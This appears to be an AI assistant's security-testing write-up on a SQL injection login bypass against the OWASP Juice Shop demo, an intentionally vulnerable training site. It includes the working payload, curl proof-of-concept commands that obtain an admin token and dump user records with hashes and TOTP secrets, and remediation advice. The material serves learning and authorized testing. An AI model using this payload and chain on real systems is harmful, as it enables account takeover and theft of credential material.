@@ -1,0 +1,68 @@
+Yeah — the headline one is a full **SQL injection authentication bypass** on the login API. Here's the breakdown.
+
+## The vulnerable endpoint
+```
+POST https://demo.owasp-juice.shop/rest/user/login
+Content-Type: application/json
+
+{"email":"' OR 1=1--","username":"' OR 1=1--","password":"x"}
+```
+
+## What actually happened (from the evidence)
+- **Baseline** with garbage creds → `401 Unauthorized` (so login works normally).
+- **With the payload** → `200 OK` and a **717-char JWT** issued, claims: `email=ad***@juice-sh.op`, `role=admin`.
+- No password was needed. The `password: "x"` field was completely ignored.
+
+So the payload logged in as the **first user record in the table**, which happens to be the admin.
+
+## Why it works
+The backend is almost certainly building the query by string concatenation instead of parameterized queries. Something like:
+
+```sql
+SELECT * FROM Users WHERE email = '<input>' AND password = '<hash>'
+```
+
+With `email = ' OR 1=1--`, that becomes:
+
+```sql
+SELECT * FROM Users WHERE email = '' OR 1=1--' AND password = '<hash>'
+```
+
+- `OR 1=1` makes the `WHERE` clause true for **every row**.
+- `--` (SQL comment) **comments out the rest of the query**, which deletes the password check entirely.
+- `SELECT *` returns the first matching row → the admin account. Whatever `password` you send never gets evaluated.
+
+That's classic **CWE-89 / OWASP A07:2021 (Identification & Authentication Failures)**. Sometimes the field is named `email`, sometimes `username` — here both were fuzzed and the injection landed on the login query.
+
+## Why it's serious (the full chain)
+The login bypass isn't just "I got one account." From the evidence, the admin JWT then unlocked two data endpoints:
+
+1. `GET /rest/user/authentication-details/` → **33 user records**, with fields including `password` (hashes), `totpsecret`, `deluxetoken`, `role`, `lastloginip`.
+2. `GET /api/Users` → same 33 records (without the password/totp fields, but still full account enumeration + roles + deluxe tokens).
+
+So the chain is: **SQLi login bypass → admin JWT → mass exposure of user records & credential material**. From there an attacker can crack password hashes offline, forge sessions, impersonate the 33 accounts, and use `totpsecret` to defeat 2FA.
+
+## PoC (authorized scope)
+```bash
+curl -s -X POST https://demo.owasp-juice.shop/rest/user/login \
+  -H 'Content-Type: application/json' \
+  -d '{"email":"'"'"' OR 1=1--","password":"x"}'
+# -> HTTP 200, token in .authentication.token
+```
+Then:
+```bash
+TOKEN=<paste token>
+curl -s https://demo.owasp-juice.shop/rest/user/authentication-details/ \
+  -H "Authorization: Bearer $TOKEN" | jq '.data | length'   # -> 33
+```
+
+## How to fix it
+- **Parameterized queries / prepared statements** everywhere the login lookup is built (or use the ORM's safe binding instead of raw string interpolation).
+- Never interpolate `email`/`username`/`password` into SQL.
+- Add **rate limiting + lockout** on `/rest/user/login` — right now it's also completely brute-forceable.
+- On success, first-row-returned should never be "admin" — scope the query to an exact match after sanitizing.
+- Server-side, don't return `password`, `totpsecret`, `deluxetoken` from `/rest/user/authentication-details/` at all; that's a separate broken-access-control issue (CWE-306).
+
+One caveat: `demo.owasp-juice.shop` is OWASP's intentionally-vulnerable Juice Shop demo, so this injection is "by design" — the technique itself is 100% real and the same payload class breaks production login forms that string-concat their SQL.
+
+Want me to write up the remediation notes / a PoC script for the report, or dig into the `/ftp/` directory-listing exposure next?
